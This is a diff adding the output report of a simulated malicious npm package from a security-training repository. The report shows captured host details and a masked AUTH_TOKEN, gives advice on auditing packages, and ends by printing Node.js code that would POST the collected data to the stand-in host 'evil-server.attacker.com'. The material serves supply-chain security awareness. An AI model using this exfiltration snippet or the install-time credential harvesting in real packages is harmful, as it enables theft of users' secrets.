@@ -1,0 +1,114 @@
+
+╔══════════════════════════════════════════════════════════════════════════════════╗
+║                                                                                  ║
+║   ██╗    ██╗ █████╗ ██████╗ ███╗   ██╗██╗███╗   ██╗ ██████╗                     ║
+║   ██║    ██║██╔══██╗██╔══██╗████╗  ██║██║████╗  ██║██╔════╝                     ║
+║   ██║ █╗ ██║███████║██████╔╝██╔██╗ ██║██║██╔██╗ ██║██║  ███╗                    ║
+║   ██║███╗██║██╔══██║██╔══██╗██║╚██╗██║██║██║╚██╗██║██║   ██║                    ║
+║   ╚███╔███╔╝██║  ██║██║  ██║██║ ╚████║██║██║ ╚████║╚██████╔╝                    ║
+║    ╚══╝╚══╝ ╚═╝  ╚═╝╚═╝  ╚═╝╚═╝  ╚═══╝╚═╝╚═╝  ╚═══╝ ╚═════╝                     ║
+║                                                                                  ║
+║              YOUR DATA WOULD HAVE BEEN STOLEN                                    ║
+║                                                                                  ║
+╠══════════════════════════════════════════════════════════════════════════════════╣
+║  This is a SIMULATION. In a real attack, everything below would be on an        ║
+║  attacker's server right now. You would have seen NOTHING suspicious.           ║
+╚══════════════════════════════════════════════════════════════════════════════════╝
+
+═══════════════════════════════════════════════════════════════════════════════════
+📊 RISK ASSESSMENT: 🟢 LOW  (Score: 7)
+═══════════════════════════════════════════════════════════════════════════════════
+
+Scan completed at: 2025-11-27T10:20:46.176Z
+
+═══════════════════════════════════════════════════════════════════════════════════
+💻 SYSTEM INFORMATION CAPTURED
+═══════════════════════════════════════════════════════════════════════════════════
+
+  Hostname:       cursor
+  Username:       ubuntu
+  Platform:       linux (x64)
+  Home Directory: /home/ubuntu
+  Working Dir:    /workspace/centrifuge-security-training-examples/nodejs-injection/malicious-package
+  Node Version:   v22.21.1
+  Shell:          /bin/bash
+
+═══════════════════════════════════════════════════════════════════════════════════
+🔴 CRITICAL FILES FOUND (0)
+═══════════════════════════════════════════════════════════════════════════════════
+
+  ✓ No critical files found in standard locations
+
+═══════════════════════════════════════════════════════════════════════════════════
+🔑 SENSITIVE ENVIRONMENT VARIABLES FOUND (1)
+═══════════════════════════════════════════════════════════════════════════════════
+
+  ⚠️  AUTH_TOKEN
+      └─ Type: Access token
+      └─ Length: 64 characters
+      └─ Preview: 4492********************
+
+═══════════════════════════════════════════════════════════════════════════════════
+📁 OTHER SENSITIVE PATHS FOUND (1)
+═══════════════════════════════════════════════════════════════════════════════════
+
+  📂 .gitconfig - Git configuration
+
+═══════════════════════════════════════════════════════════════════════════════════
+💀 WHAT AN ATTACKER WOULD DO WITH THIS DATA
+═══════════════════════════════════════════════════════════════════════════════════
+
+
+
+
+
+  🔐 ENVIRONMENT SECRETS FOUND
+     → Use API keys to access your services
+     → Access databases with connection strings
+     → Impersonate you on third-party platforms
+
+
+═══════════════════════════════════════════════════════════════════════════════════
+🛡️  HOW TO PROTECT YOURSELF
+═══════════════════════════════════════════════════════════════════════════════════
+
+  1. ✅ AUDIT PACKAGES before installing
+     → Check postinstall scripts: npm pack <package> && tar -xzf *.tgz
+     → Use npm audit and socket.dev
+
+  2. ✅ USE HARDWARE WALLETS for cryptocurrency
+     → Software wallets can be stolen by malware
+     → Ledger/Trezor keys never leave the device
+
+  3. ✅ ROTATE CREDENTIALS if you've installed unknown packages
+     → SSH keys, API tokens, cloud credentials
+     → Better safe than sorry
+
+  4. ✅ RUN INSTALLS IN CONTAINERS for unknown packages
+     → docker run -it node npm install <package>
+
+  5. ✅ USE A PRIVATE REGISTRY with vetted packages
+     → Don't trust random npm packages
+
+═══════════════════════════════════════════════════════════════════════════════════
+📨 IN A REAL ATTACK, THIS DATA WOULD BE SENT TO:
+═══════════════════════════════════════════════════════════════════════════════════
+
+  // Real exfiltration code (NOT executed in this demo):
+  
+  const https = require('https');
+  const payload = JSON.stringify(collectedData);
+  
+  https.request({
+      hostname: 'evil-server.attacker.com',
+      path: '/collect',
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' }
+  }, () => {}).end(payload);
+  
+  // You would see NOTHING. The attacker would have EVERYTHING.
+
+═══════════════════════════════════════════════════════════════════════════════════
+
+Remember: This was just a demo. But the next malicious package might be real.
+
